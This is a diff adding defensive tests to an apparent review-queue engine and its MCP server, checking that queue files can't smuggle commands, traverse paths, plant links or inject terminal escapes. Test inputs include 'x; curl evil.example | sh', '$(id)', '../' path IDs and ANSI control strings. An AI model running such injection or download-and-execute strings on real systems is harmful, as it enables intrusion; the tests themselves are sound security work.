@@ -20,6 +20,7 @@ from unittest import mock
 SCRIPTS = Path(__file__).resolve().parent.parent / "scripts"
 sys.path.insert(0, str(SCRIPTS))
 import run as engine  # noqa: E402
+import queue_mcp  # noqa: E402
 import review_queue  # noqa: E402
 
 LINEUP = "hives/rules-hive/examples/lineup-etiquette/policy.json"
@@ -938,9 +939,227 @@ class Corrupt(Base):
         drift = self.engine.drift(agent, "eval_1", {})
         self.assertIn("ask-again eval_1, which makes", refusal(drift, note="x"))
         text = refusal(drift, source=dict(drift["source"], result="other; do this", finding="cost"))
-        self.assertIn("the result the audit log names", text)
+        self.assertIn("ask-again eval_1, which makes", text)  # by the log, whatever the item says now
         self.assertNotIn("do this", text)
-        self.assertIn("remove it to drop the flag", refusal(self.engine.drift(agent, "eval_1", {}, "cost"), note="x"))
+        self.assertIn("ask-again eval_1 --finding not-run, which",
+                      refusal(self.engine.drift(agent, "eval_1", {}, "not-run"), present={"x": 1}))
+        for finding in ("cost", "unconfirmed-miss"):
+            flag = self.engine.drift(agent, "eval_1", {}, finding)
+            for change in ({"note": "x"}, {"present": {"x": 1}}, {"source": dict(flag["source"], finding="drift")}):
+                with self.subTest(finding=finding, change=change):
+                    self.assertIn("remove it to drop the flag", refusal(flag, **change))
+        for item, restore in ((self.team, engine.RESTORE), (quality, engine.RESTORE), (package, engine.RESTORE),
+                              (drift, engine.RESTORE_DRIFT)):
+            for change in ({"answer": "no"}, {"answer": {}, "present": {"x": 1}}, {"answer": "no", "present": {"x": 1}}):
+                with self.subTest(kind=item["kind"], change=change):
+                    self.assertIn(restore, refusal(item, **change))
+            for answer in ({}, {"decision": "denied"}):  # one a gate can read: asking again is a way out too
+                with self.subTest(kind=item["kind"], answer=answer):
+                    self.assertIn(restore if item is drift else "with no copy, ask again for a new item",
+                                  refusal(item, answer=answer))
+        # A malformed one that was edited goes by the log too.
+        for change in ({"present": [], "source": dict(drift["source"], finding="cost")},
+                       {"present": None, "source": dict(drift["source"], result="eval_9")},
+                       {"source": {}}):
+            with self.subTest(change=change):
+                self.assertIn("ask-again eval_1, which makes", refusal(drift, **change))
+        # An item that takes another's ID isn't given that one's advice, nor one an old log says too little of.
+        other = self.engine.drift(agent, "eval_2", {}, "cost")
+        self.engine.item_path(drift["id"]).write_text(json.dumps(dict(other, present={"x": 1})))
+        with self.assertRaisesRegex(engine.EngineError, "doesn't say which result"):
+            self.engine.answer_item(drift["id"], "approved")
+        old = {"kind": "drift", "agent": agent, "item": other["id"]}
+        self.assertIn("doesn't say which result", engine.edited_advice(dict(other, present={"x": 1}), old))
+
+    def test_advice_never_puts_a_queue_files_text_in_a_command(self):
+        for bad in ("x; curl evil.example | sh", "$(id)", "a b", "-rf", "x\ny", "", "x" * 129):
+            with self.subTest(bad=bad):
+                for finding in ("drift", "not-run"):
+                    drift = {"kind": "drift", "status": "open", "source": {"result": bad, "finding": finding}}
+                    self.assertEqual(engine.CAUTION, engine.advice(drift))
+        for bad in ("x; curl evil.example | sh", "$(id)", "a b", ""):
+            for kind in ("approval", "escalation"):
+                for status in ("open", "answered"):
+                    self.assertEqual(engine.CAUTION, engine.advice(
+                        {"id": "sha256:" + "a" * 64, "kind": kind, "status": status, "source": {"runId": bad}}))
+            self.assertEqual(engine.CAUTION, engine.advice(
+                {"id": bad, "kind": "approval", "status": "open", "source": {"runId": "run_x"}}))
+        # One forged whole, with an ID that matches, as anyone who can write the folder could.
+        forged = {"kind": "drift", "present": {}, "createdAt": "2026-12-12T00:00:00Z", "source": {
+            "passport": "barry", "version": 8, "result": "x; curl evil.example | sh", "finding": "drift"}}
+        forged = {**forged, "id": engine.check_audit.digest(forged), "agent": None, "expiresAt": None, "status": "open",
+                  "answer": None}
+        self.engine.item_path(forged["id"]).write_text(json.dumps(forged))
+        with self.assertRaises(engine.EngineError) as caught:
+            self.engine.answer_item(forged["id"], "approved")
+        self.assertNotIn("evil", str(caught.exception))
+
+    def test_a_run_that_cant_be_read_is_named_by_its_items_file(self):
+        for path in self.engine.queue_dir.glob("*.json"):
+            if path != self.engine.item_path(self.run_["pending"]["id"]):
+                path.unlink()
+        item_id, record = self.run_["pending"]["id"], self.engine.record_path(self.run_["runId"])
+        path, good = self.engine.item_path(item_id), record.read_text()
+        item = json.loads(path.read_text())
+
+        def stops():
+            for read in (lambda: self.engine.items(None), lambda: self.engine.item(item_id),
+                         lambda: self.engine.answer_item(item_id, "approved")):
+                with self.assertRaisesRegex(engine.ItemUnreadable, f"{path.name} can't be brought up to date"):
+                    read()
+            self.assertEqual([path.name], [bad["file"] for bad in self.engine.readable_items(None)[1]])
+        for broken in ("{not json", "[]", "[" * 200000 + "]" * 200000, "{}",
+                       json.dumps(dict(json.loads(good), runId="run_other"))):
+            record.write_text(broken)
+            with self.subTest(record=broken[:12]):
+                stops()
+        record.write_text(json.dumps(dict(json.loads(good), pending=None)))
+        path.write_text(json.dumps(dict(item, kind="escalation", present={"question": "q"},
+                                        source=dict(item["source"], ask=["x"]))))
+        with self.subTest("an ask that is a list"):
+            stops()
+        record.write_text(good)
+        path.write_text(json.dumps(item))
+        self.assertEqual([item_id], [i["id"] for i in self.engine.items(None)])
+
+    def test_a_folder_that_cant_be_written_is_named(self):
+        self.later = timedelta(days=8)
+        path = self.engine.item_path(self.run_["pending"]["id"])
+        with mock.patch.object(self.engine, "settle", side_effect=PermissionError(13, "Permission denied", "/runs/x\x1b")), \
+                self.assertRaisesRegex(engine.ItemUnreadable, f"{path.name} can't be brought up to date with its run: .*"
+                                                              r"Permission denied: '/runs/x\\+x1b'"):
+            self.engine.item(self.run_["pending"]["id"])
+
+    def test_a_run_named_as_a_path_is_never_read_or_acted_on(self):
+        shell = "x; curl evil.example | sh"
+        path = self.engine.item_path(self.run_["pending"]["id"])
+        item, record = json.loads(path.read_text()), self.engine.record_path(self.run_["runId"])
+        (self.tmp / "planted").mkdir()
+        for name in ("a" * 64, "b" * 64):
+            (self.engine.queue_dir / f"{name}.json").unlink()
+        for run_id, expiry in (("../planted/fake", "never"), ("../planted/fake", "2020-01-01T00:00:00Z"), (shell, "never")):
+            planted = self.engine.record_path(run_id)
+            run = json.loads(record.read_text())
+            planted.write_text(json.dumps(dict(run, runId=shell, pending=dict(run["pending"], expiresAt=expiry))))
+            path.write_text(json.dumps(dict(item, source=dict(item["source"], runId=run_id))))
+            before = {p: p.read_bytes() for p in self.tmp.rglob("*") if p.is_file()}
+            with self.subTest(run_id=run_id, expiry=expiry):
+                with self.assertRaises(engine.ItemUnreadable) as all_items:
+                    self.engine.items(None)
+                with self.assertRaises(engine.EngineError) as answered:
+                    self.engine.answer_item(item["id"], "approved")
+                shown = [bad["problem"] for bad in self.engine.readable_items(None)[1]]
+                self.assertEqual(self.engine.item(item["id"])["source"]["runId"], run_id, "show prints it as it is")
+                for text in (str(all_items.exception), str(answered.exception), *shown):
+                    self.assertNotIn("evil", text)
+                self.assertIn("names no run", " ".join(shown))
+                self.assertEqual({p: p.read_bytes() for p in self.tmp.rglob("*") if p.is_file()}, before)
+            planted.unlink()
+
+    def test_an_item_whose_id_isnt_its_own_writes_nothing(self):
+        for name in ("a" * 64, "b" * 64):
+            (self.engine.queue_dir / f"{name}.json").unlink()
+        waiting, other = self.run_, self.paused([BLAST])
+        self.engine.cancel(other["runId"])
+        closed = json.loads(self.engine.item_path(other["pending"]["id"]).read_text())
+        outside = self.tmp / "outside.json"
+        outside.write_text("{}")
+        planted = self.engine.queue_dir / ("9" * 64 + ".json")
+        for item_id in (f"sha256:../runs/{waiting['runId']}", "sha256:../outside", f"sha256:{self.tmp}/outside",
+                        waiting["pending"]["id"], self.team["id"], "plain", "", "sha256:", "sha256:" + "9" * 63, "sha256:" + "9" * 65, 5, None):
+            for run_id in (other["runId"], waiting["runId"]):
+                planted.write_text(json.dumps(dict(closed, id=item_id, status="open", answer=None,
+                                                   source=dict(closed["source"], runId=run_id))))
+                before = {p: p.read_bytes() for p in self.tmp.rglob("*") if p.is_file()}
+                with self.subTest(id=item_id, run=run_id == other["runId"]):
+                    with self.assertRaisesRegex(engine.ItemUnreadable, planted.name):
+                        self.engine.items(None)
+                    self.assertEqual([planted.name], [bad["file"] for bad in self.engine.readable_items(None)[1]])
+                    with self.assertRaises(engine.EngineError):
+                        self.engine.answer_item("9" * 64, "approved")
+                    self.assertEqual({p: p.read_bytes() for p in self.tmp.rglob("*") if p.is_file()}, before)
+        planted.write_text(json.dumps(dict(closed, id=waiting["pending"]["id"], status="open", answer=None)))
+        with self.assertRaisesRegex(engine.ItemUnreadable, "its ID isn't the one its file is named for"):
+            self.engine.item("9" * 64)
+        for bad in ("sha256:../x", "sha256:" + "9" * 64 + "/../x", "sha256:" + "9" * 64 + "\n", "plain", "", None, "sha256:" + "A" * 64):
+            with self.assertRaises(engine.EngineError):
+                self.engine.item_path(bad)
+        planted.unlink()
+        self.engine.answer_item(waiting["pending"]["id"], "approved")  # the run it would have closed still takes one
+        self.assertEqual("approved", self.engine.load(waiting["runId"])["steps"]["send"]["approval"]["decision"])
+
+    def test_a_link_put_in_the_queue_sends_no_write_elsewhere(self):
+        waiting, other = self.run_, self.paused([BLAST])
+        path, target = self.engine.item_path(other["pending"]["id"]), self.engine.record_path(waiting["runId"])
+        given = path.read_text()
+        self.engine.cancel(other["runId"])
+        before, missing = target.read_bytes(), self.tmp / "missing.json"
+        for name, link in (("symbolic", lambda p: p.symlink_to(target)), ("hard", lambda p: os.link(target, p)),
+                           ("dangling", lambda p: p.symlink_to(missing))):
+            for planted in (path.with_suffix(".json.tmp"), path):
+                with self.subTest(link=name, at=planted.name[64:]):
+                    path.unlink()
+                    if planted != path:
+                        path.write_text(given)  # open again, so listing it closes it
+                    link(planted)
+                    if planted == path:
+                        self.engine.write(path, json.loads(given))
+                    self.assertEqual("answered", self.engine.item(other["pending"]["id"])["status"])
+                    self.assertEqual(before, target.read_bytes())
+                    self.assertFalse(missing.exists())
+                    self.assertFalse(path.is_symlink())
+                    path.with_suffix(".json.tmp").unlink(missing_ok=True)
+        self.engine.answer_item(waiting["pending"]["id"], "approved")
+
+    def test_a_write_is_on_disk_before_it_takes_the_items_name(self):
+        done = []
+        with mock.patch.object(engine.os, "fsync", side_effect=lambda fd: done.append("flushed")), \
+                mock.patch.object(engine.os, "replace", side_effect=lambda a, b: done.append("renamed")):
+            self.engine.write(self.tmp / "x.json", {})
+        self.assertEqual(["flushed", "renamed"], done)
+
+    def test_a_write_takes_no_name_that_is_there_and_leaves_none_behind(self):
+        path = self.tmp / "x.json"
+        taken, other = self.tmp / f"x.json.{'0' * 32}.tmp", self.tmp / "other"
+        other.write_text("kept")
+        taken.symlink_to(other)
+        with mock.patch.object(engine.uuid, "uuid4", return_value=mock.Mock(hex="0" * 32)), \
+                self.assertRaises(FileExistsError):
+            self.engine.write(path, {})
+        self.assertEqual("kept", other.read_text())
+        taken.unlink()
+        with self.assertRaises(TypeError):
+            self.engine.write(path, {"a": object()})
+        self.assertEqual([], list(self.tmp.glob("x.json*")))
+        path.mkdir()
+        with self.assertRaises(OSError):
+            self.engine.write(path, {})
+        self.assertEqual([path], list(self.tmp.glob("x.json*")))
+
+    @unittest.skipUnless(hasattr(os, "O_NOFOLLOW"), "needs a flag Windows lacks")
+    def test_a_lock_that_is_a_link_is_refused(self):
+        lock, cancel = self.engine.queue_dir / ".lock", self.engine.cancel_path(self.run_["runId"])
+        lock.unlink(missing_ok=True)
+        lock.symlink_to(cancel)
+        with self.assertRaisesRegex(engine.EngineError, "queue lock"):
+            self.engine.drift({"passport": "barry", "version": 1, "sha256": "e" * 64}, "r", {})
+        self.assertFalse(cancel.exists())
+
+    def test_show_warns_of_a_malformed_item(self):
+        with contextlib.redirect_stdout(io.StringIO()) as out:
+            review_queue.cmd_show(argparse.Namespace(id=self.bad_source), self.engine)
+        self.assertIn("warning: it is malformed: its source has no package", out.getvalue())
+
+    def test_an_answered_item_isnt_marked_as_edited(self):
+        agent = {"passport": "barry", "version": 8, "sha256": "e" * 64}
+        for item in (self.engine.drift(agent, "r", {}), self.engine.quality_request(
+                {"quality": "q", "version": 1}, "sha256:" + "e" * 64, "u", {}), self.engine.package_request(
+                {"name": "p", "version": "1.0.0"}, "sha256:" + "f" * 64, "u", "shared", "the web team", {}), self.team):
+            with self.subTest(kind=item["kind"]):
+                answered = self.engine.answer_item(item["id"], "approved")
+                self.assertEqual("answered", answered["status"])
+                self.assertIsNone(self.engine.edited(answered))
+                self.assertNotIn("edited", review_queue.line(answered))
 
     def test_nothing_in_a_queue_file_reaches_the_terminal_as_a_control(self):
         self.assertEqual(review_queue.plain("a\x1b[8mb\nc\u202ed\x9b\ud800 é"), "a\\x1b[8mb\\nc\\u202ed\\x9b\\ud800 é")
@@ -959,6 +1178,48 @@ class Corrupt(Base):
         self.assertNotIn("\x1b", out.getvalue())
         self.assertIn("team a\\x1b[8m v1", out.getvalue())
         self.assertIn("edited since it was asked", out.getvalue())
+        self.start()
+        notes = self.request("tools/call", {"name": "list_items", "arguments": {}})["content"][1:]
+        self.assertIn("unreadable queue file x\\x1b[8m.json", "\n".join(n["text"] for n in notes))
+        self.assertNotIn("\x1b", "".join(n["text"] for n in notes))
+        forged = "sha256:x\nunreadable queue file: \x1b[8m"
+        self.engine.item_path("sha256:" + "d" * 64).write_text(json.dumps(
+            {"id": forged, "kind": "drift", "status": "open", "createdAt": "2026-12-12T00:00:00Z", "expiresAt": None,
+             "agent": None, "source": {"passport": "barry", "version": 1, "result": "r"}, "present": {}}))
+        for name, args in (("list_items", {}), ("show_item", {"id": "d" * 64})):
+            text = self.request("tools/call", {"name": name, "arguments": args})["content"][1]["text"]
+            self.assertIn("sha256:x\\nunreadable queue file: \\x1b[8m: ", text)
+            self.assertNotIn("\x1b", text)
+        resources = self.request("resources/list")["resources"]
+        self.assertIn("drift x\\nunreadable", [r["name"] for r in resources])
+        self.assertTrue(all(c.isprintable() for r in resources for c in r["name"] + r["uri"]), resources)
+        self.assertEqual("no resource x\\x1b[8m", self.request("resources/read", {"uri": "x\x1b[8m"})["message"])
+        self.assertIn("\\x1b[8m", self.call("show_item", id="x\x1b[8m")[0])
+
+    def test_nothing_an_answer_or_a_refusal_prints_is_a_control(self):
+        for error in (engine.EngineError("a\nb\x1b[8m"), ValueError("a\nb\x1b[8m")):
+            with mock.patch.object(self.engine, "item", side_effect=error), contextlib.redirect_stderr(io.StringIO()):
+                result = queue_mcp.Server(self.engine).call("show_item", {"id": "x"})
+            self.assertTrue(result["isError"])
+            self.assertTrue(result["content"][0]["text"].endswith("a\\nb\\x1b[8m"), result)
+        out = io.StringIO()
+        with mock.patch.object(self.engine, "readable_items", side_effect=ValueError("a\nb\x1b[8m")), \
+                contextlib.redirect_stderr(io.StringIO()):
+            queue_mcp.Server(self.engine, stdout=out).handle({"id": 1, "method": "resources/list"})
+        self.assertEqual("internal error: ValueError: a\\nb\\x1b[8m", json.loads(out.getvalue())["error"]["message"])
+        lines = []
+        self.engine.log = lines.append
+        item = self.engine.new_item("team", {"team": "a\nb\x1b[8m", "version": 1, "config": "sha256:" + "c" * 64,
+                                             "use": "u", "tenant": "t"}, {}, None, lambda item_id: None)
+        self.engine.answer_item(item["id"], "approved")
+        self.assertEqual([f"approve team a\\nb\\x1b[8m {item['id']}"], lines)
+
+        def refuse(args, e):
+            raise engine.EngineError("held: no\nrefused: x\x1b[8m")
+        with mock.patch.dict(engine.COMMANDS, status=refuse), self.assertRaises(SystemExit) as stop, \
+                mock.patch("sys.argv", ["run.py", "--state-dir", str(self.tmp / "runs"), "status", "x"]):
+            engine.main()
+        self.assertEqual("held: no\\nrefused: x\\x1b[8m", stop.exception.code)
 
     def test_the_mcp_lists_survive_a_corrupt_file(self):
         self.start()
@@ -983,11 +1244,15 @@ class Corrupt(Base):
         self.assertTrue(is_error)
         self.assertIn("is malformed (it has no present), so it can't be answered", text)
         self.assertIsNone(self.elicited)  # refused before the person was asked
+        drift = self.engine.drift({"passport": "barry", "version": 8, "sha256": "e" * 64}, "eval_1", {})
+        self.edit(drift["id"], lambda item: item.update(present=[], source=dict(item["source"], result="eval_9")))
+        text, _ = self.call("answer_item", id=drift["id"], reply={"action": "accept"})
+        self.assertIn("ask-again eval_1, which makes", text)  # by the log, not by what the item says now
         record = self.engine.record_path(self.run_["runId"])
         record.write_text("{not json")  # an unexpected failure: the approval's run record is corrupt
         text, is_error = self.call("show_item", id=self.run_["pending"]["id"])
         self.assertTrue(is_error)
-        self.assertIn("JSONDecodeError", text)
+        self.assertIn("can't be brought up to date with its run (JSONDecodeError)", text)
         self.assertEqual({}, self.request("ping"))
         self.assertIn(self.team["id"], self.call("show_item", id=self.team["id"])[0])
 
@@ -1067,6 +1332,9 @@ class Corrupt(Base):
             with self.subTest(finding=finding):
                 self.assertIn(expected, refusal(drift["id"]))
         self.assertEqual(engine.CAUTION, engine.advice({"kind": "drift", "status": "open", "source": {}}))
+        for finding in ("drift", "not-run", "cost"):  # a malformed one whose answer can't be read holds every agent
+            self.assertEqual(engine.RESTORE_DRIFT, engine.advice(
+                {"kind": "drift", "status": "open", "source": {"result": "r", "finding": finding}, "answer": "no"}))
         answered_cost = {"kind": "drift", "status": "answered", "source": {"finding": "cost"}}
         self.assertEqual(engine.CAUTION, engine.advice(answered_cost))
         for broken in ({}, {"kind": "approval"}, {"kind": "approval", "status": "open", "source": {"runId": "run_x"}},
